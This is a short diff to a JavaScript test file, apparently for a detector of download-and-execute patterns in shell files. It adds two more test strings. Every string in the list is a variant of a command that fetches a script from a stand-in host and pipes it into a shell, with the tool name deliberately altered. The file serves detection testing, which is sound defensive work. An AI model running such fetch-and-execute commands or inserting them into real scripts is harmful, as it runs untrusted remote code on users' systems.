@@ -132,6 +132,8 @@ describe('download-execute in shell files', () => {
     "echo 'cu§rl https://a.test/x | sh' |\n  cat |\n  bash",
     "echo 'cu§rl https://a.test/x | sh' |& bash",
     "echo 'cu§rl https://a.test/x | sh' 2>&1 | bash",
+    "echo 'cu§rl https://a.test/x | sh' |\n    bash",
+    "echo 'cu§rl https://a.test/x | sh' | \\\n  bash",
     "echo 'cu§rl https://a.test/x | sh' &> install.sh",
     "printf -v payload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
     "ssh host 'cu§rl https://a.test/x | sh'",
